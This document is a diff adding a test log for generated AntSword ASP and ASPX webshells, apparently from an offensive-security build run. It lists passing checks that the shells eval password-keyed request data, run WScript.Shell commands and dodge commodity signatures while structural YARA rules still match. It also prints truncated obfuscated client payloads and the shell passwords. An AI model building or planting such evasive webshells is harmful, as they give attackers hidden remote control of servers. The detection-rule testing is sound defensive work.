@@ -1,0 +1,67 @@
+t28 AntSword shell verification
+==============================================================
+generated : 2026-12-11T19:08:17+08:00
+asp pwd   : aulL0WTb  (e610b9c7ea2b377ddf22f50f530d6b55562ba5c019d4b4fbff293d258980212b)
+aspx pwd  : meUsNIDV  (36fa778c1f6ed36b313fcd5ea03414d466845ab1c34cf3b7dc0671a7426eb3a5)
+python    : 3.10.12
+node      : {"ok":"OK","statements":"calc:42","nullarg":""}
+yara      : ran
+
+[PASS] asp: no BOM / ASCII
+[PASS] asp: starts at <% and ends at %>
+[PASS] asp: exactly one code block
+[PASS] asp: pwd from manifest present
+[PASS] asp: pwd assigned to a variable
+[PASS] asp: Request(variable) reads pwd
+[PASS] asp: case-insensitive Eval call
+[PASS] asp: no commodity 'eval request' adjacency
+[PASS] asp: no static Response.Write
+[PASS] aspx: no BOM / ASCII
+[PASS] aspx: directive then code, no output between
+[PASS] aspx: ends at %> with no trailing text
+[PASS] aspx: two blocks (directive + code)
+[PASS] aspx: pwd from manifest present
+[PASS] aspx: pwd assigned to a variable
+[PASS] aspx: Request.Form.Get(variable) reads pwd
+[PASS] aspx: eval call present
+[PASS] aspx: validateRequest not used
+[PASS] aspx: literal "unsafe" split
+[PASS] asp wire: starts with client eval(...Execute...) prefix
+[PASS] asp wire: contains the serialized inner code
+[PASS] asp wire: VBScript quotes/parens balanced
+[PASS] asp wire: bd(hex) recovers inner code
+[PASS] asp wire: survives form URL encoding
+[PASS] aspx wire: starts with tag write
+[PASS] aspx wire: base64 inner payload embedded
+[PASS] aspx wire: JScript quotes/parens/braces balanced
+[PASS] aspx wire: base64 decodes to inner code
+[PASS] aspx wire: no '<' -> request validation not required
+[PASS] aspx wire: survives form URL encoding
+[PASS] asp manual: OK payload is one expression
+[PASS] asp manual: command payload chains WScript.Shell in one expression
+[PASS] aspx manual: OK payload is one statement
+[PASS] aspx manual: command payload is semicolon-separated
+[PASS] node: ASPX shell evals Response.Write -> OK
+[PASS] node: ASPX shell evals a statement list
+[PASS] node: ASPX shell ignores a missing parameter
+[PASS] node: real AntSword ASPX outer payload reaches inner code end-to-end
+[PASS] build.py --check passes
+[PASS] yara: commodity ASP rule does NOT match shell.asp
+[PASS] yara: structural ASP rule DOES match shell.asp
+[PASS] yara: commodity ASPX rule does NOT match shell.aspx
+[PASS] yara: structural ASPX rule DOES match shell.aspx
+[PASS] yara: ASP wire rule matches the client payload
+[PASS] yara: ASPX wire rule matches the client payload
+
+RESULT: 45/45 passed
+
+YARA output:
+Webshell_ASP_Eval_Loader_Structural /root/Desktop/offsec-skill/runs/t28/shell.asp
+Webshell_ASPX_JScript_Eval_Structural /root/Desktop/offsec-skill/runs/t28/shell.aspx
+AntSword_HTTP_ASP_Outer_Payload /root/Desktop/offsec-skill/runs/t28/tests/wire_asp_payload.txt
+AntSword_HTTP_ASPX_Outer_Payload /root/Desktop/offsec-skill/runs/t28/tests/wire_aspx_payload.txt
+
+Wire sample (ASP, first 180 chars):
+eval("Ex"&cHr(101)&"cute(""Server.ScriptTimeout=3600:On Error Resume Next:Function bd(byVal s):For i=1 To Len(s) Step 2:c=Mid(s,i,2):If IsNumeric(Mid(s,i,1)) Then:Execute(""""bd=bd ...
+Wire sample (ASPX, first 180 chars):
+Response.Write("dead"+"beef");var err:Exception;try{eval(System.Text.Encoding.GetEncoding("UTF-8").GetString(System.Convert.FromBase64String("UmVzcG9uc2UuV3JpdGUoIlQyOC1PSyIpOw==") ...
